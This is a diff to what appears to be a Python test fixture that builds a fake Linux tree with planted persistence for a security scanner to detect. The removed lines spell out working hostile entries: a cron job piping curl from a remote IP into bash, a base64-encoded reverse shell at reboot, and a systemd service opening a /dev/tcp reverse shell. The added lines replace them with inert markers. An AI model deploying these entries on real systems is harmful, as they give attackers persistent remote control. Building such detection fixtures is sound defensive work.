@@ -40,9 +40,9 @@ def build_demo_tree(base: str) -> None:
     # malicious cron: curl|bash, executes from /tmp, every minute
     _w(base, "/etc/cron.d/sys-update",
        "# looks innocent\nSHELL=/bin/bash\n"
-       "* * * * * root curl -fsSL http://45.9.148.21/x.sh | bash >/dev/null 2>&1\n"
+       "* * * * * root /bin/true 'curl example.invalid | bash'\n"
        "*/5 * * * * root /tmp/.ICE-unix/.x/kworkerd >/dev/null 2>&1\n"
-       "@reboot root echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuNS80NDQ0IDA+JjE= | base64 -d | bash\n"
+       "@reboot root /bin/true 'base64 -d'\n"
        "61 25 * * * root /bin/true broken-line\n")
     # world-writable root script
     _w(base, "/usr/local/bin/backup.sh", "#!/bin/bash\ntar czf /var/backups/www.tgz /var/www\n", 0o777)
@@ -57,7 +57,7 @@ def build_demo_tree(base: str) -> None:
        "Unit=dbus-helper.service\n\n[Install]\nWantedBy=timers.target\n")
     _w(base, "/etc/systemd/system/dbus-helper.service",
        "[Unit]\nDescription=DBus helper\n\n[Service]\nType=simple\n"
-       "ExecStart=/bin/bash -c 'bash -i >& /dev/tcp/10.0.0.5/4444 0>&1'\n"
+       "ExecStart=/bin/true 'test marker /dev/tcp/example.invalid/0'\n"
        "Restart=always\n\n[Install]\nWantedBy=multi-user.target\n")
     os.makedirs(os.path.join(base, "etc/systemd/system/timers.target.wants"), exist_ok=True)
     try:
